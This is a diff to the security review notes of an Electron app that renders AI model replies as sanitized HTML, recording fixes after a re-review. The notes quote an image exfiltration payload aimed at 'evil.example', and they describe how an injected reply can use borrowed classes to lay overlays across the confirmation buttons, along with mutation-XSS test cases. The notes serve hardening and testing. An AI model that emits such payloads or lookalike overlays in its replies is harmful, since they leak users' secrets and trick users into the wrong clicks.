@@ -217,10 +217,66 @@ Fixed after it:
 
 Open from it:
 - B3 (images in the plan box, confirmed) and B6 (a request live before its event).
-- What `md()` still lets through: `class` (a reply can borrow the app's classes, `perm` or `primary`, to look like a
-  card, without controls), `tabindex`, `popover`, ARIA attributes; and a raw `<span class="img-ref" data-src="…">`
-  written by the model becomes a thumbnail when the reply ends, as a Markdown image does (main's `images:load`
-  decides what it reads). Proposal if wanted: forbid `class` except on `code` (marked's `language-*`) with an
-  `uponSanitizeAttribute` hook, and build the placeholder's marker from a property instead of a class.
+- ~~What `md()` still lets through: `class` … `tabindex`, `popover`, ARIA attributes~~. Corrected by the re-review
+  below: a borrowed `class` was not cosmetic but an overlay over the card's buttons (must fix), and a Markdown image
+  of a finished reply fetched its https URL with no click (must fix). Both fixed, with `tabindex`, `role` and ARIA.
 - Not verified: the window itself after the `md()` change (no UI check ran; a short re-review of the change
   follows); replies with raw HTML in real sessions that relied on inline styles now render without them.
+
+## Re-review of the `md()` change (Opus 5.5, high, 2026-12-04)
+
+The re-review ran the real `index.html` (CSP, `style.css`, marked 18.1.2, DOMPurify 3.4.17, `model-html.js`,
+`AppUi.md`) in a hidden Electron window on 32 cases and a layout probe (its harness: the session scratchpad's
+`rereview-md/`). Checked out: every forbidden tag and attribute is gone; DOMPurify's defaults strip `javascript:`,
+`data:` and `vbscript:` links and the handlers; the mutation-XSS classics are inert; no clobbering of `api`, `AppUi`,
+`ModelHtml` or `document.*`; the only HTML sinks are the `md()` calls and highlight.js output.
+
+Fixed after it (second fix round, after merging `feat/sdk-backend` 55b1849):
+- **A borrowed class covered the card's buttons (must fix).** Measured at 1188×839: a plan with
+  `<div class="fp-confirm">…</div>` covered the whole window (`.fp-confirm`, style.css), so "Implement on
+  Autopilot", "Keep planning with feedback…" and the composer were under it; `<div class="toast">Keep planning
+  (recommended)</div>` (fixed, z-index 1100, `pointer-events: none`) lay over "Implement on Autopilot" with the clicks
+  passing through; in a reply `toast toast-bottom` floated over the composer. Now `ModelHtml.attributeHook` (app.js's
+  only DOMPurify hook; md() is the window's only sanitize call) keeps a class only through `classFilter`:
+  `language-[\w+#.-]+` on `CODE` (marked's fenced code; highlight.js never runs on md() output) and `img-ref` on
+  `SPAN` (the image placeholder). It also keeps `data-*` only as the placeholder's `data-src` and `data-alt` (a
+  `<span data-path>` opened a file through `bindLinks`), and the link `file:` rule moved into it. Rerun of the
+  harness: no class survives, `elementFromPoint` at both buttons hits the buttons.
+- **A Markdown image sent data out when a reply finished (must fix).** `imageRefs` → `thumb` → `loadImage` set
+  `<img src="https://…">` and the CSP allowed `img-src https:`: `![x](https://evil.example/?d=<secret>)` at the end of
+  an injected reply fetched with no click, as did a hand-written `<span class="img-ref" data-src="https://…">`. Now
+  `UiState.imageSource` sorts a source into `inline` (a raster `data:` URL), `web` (`http(s):`) and `file`; a web
+  image is a chip "🖼 Open <name> in the browser" that opens it through `open:link` on a click (the browser shows the
+  address), never loaded by the window. Chosen over a load through main into a data URL: no new network code in main
+  (redirects, size, type, proxy, timeouts) and the click shows where it goes. The CSP is now `img-src data:` (`blob:`
+  was unused; every image the window shows is a data URL; main sets no CSP header). Rerun: the probe's direct
+  `<img src="https://…">` is blocked by the CSP and no request leaves the window (the reviewer's run had one).
+- **Task lists lost their boxes (should fix).** marked's `<input type=checkbox disabled>` is forbidden; its
+  `checkbox` renderer is now `ModelHtml.checkbox`: "☐ " or "☑ " as text (tight and loose lists).
+- **Item 4, the cheap part:** `tabindex` (a positive one took the Tab order), `role` and every ARIA attribute
+  (`ALLOW_ARIA_ATTR: false`: `role="button" aria-label="Implement"` fooled a screen reader), `<font>`, `bgcolor`,
+  `<marquee>`, `<blink>`, `<meter>` and `<progress>` (lookalike widgets in the flow) are forbidden too; the unit test's
+  reviewed list of DOMPurify's default tags is updated.
+- Tests: `model-html.test.mjs` (classFilter, attributeHook on DOMPurify's hook events, the checkbox renderer with
+  marked, the CSP, `loadImage`'s and `thumb`'s web branch, one hook in app.js and no sanitize elsewhere),
+  `ui-state.test.mjs` (`imageSource`). Seeded faults: 19, all caught. The design's "Model-written HTML" and "Web
+  images" paragraphs (5.2) say what md() and the window do; the 2026-11-04 image design notes the CSP change.
+
+Open from it:
+- **R1. Web images are never shown inline.** Badges and diagrams in replies are chips now. If wanted, a click could
+  load the image through main into a data URL (as `images:load` does for files, with a size cap, a type sniffed
+  from the bytes, no redirects to private addresses) and show the thumbnail in place.
+- **R2. Kept and judged harmless:** `popover`, `hidden`, `inert`, `draggable`, `title` (no control can open a popover;
+  hidden and inert act on the element itself); `<map><area href>` (inert without an `<img usemap>`); `<canvas>`,
+  `<template>`, `<slot>` (draw or show nothing by themselves); `name` on links (DOMPurify's `SANITIZE_DOM` keeps
+  `document.*` from being clobbered; the re-review checked the app's globals).
+- **R3. A model-written `.img-ref` span** is still a thumbnail when the reply ends, as a Markdown image is: a local
+  file inside the session folder is shown, one outside needs a click, a web one is a chip. Same power as `![x](…)`.
+- **R4. Chrome reports "Executing inline event handler violates … script-src 'self'"** for three of the harness's
+  cases (`<details open ontoggle>`, two mutation-XSS cases) while DOMPurify parses them: the CSP blocks the handler,
+  and the sanitized output has none. Seen in the reviewer's run as well.
+- **D6. The hidden-window harness is not committed.** A proposal: an opt-in test like the live ones (e.g.
+  `COPILOT_WINDOW_TEST=1`), `electron/test/window-md.test.mjs` starting `electron.exe` on a fixture `main.cjs` that
+  loads `renderer/index.html` with a stub `api` preload, renders the cases through `AppUi.md`, runs the layout probe
+  and fails on a forbidden element, a surviving class, a request that leaves the window or a button covered at its
+  centre. It needs a display (not headless CI) and about 5 s.
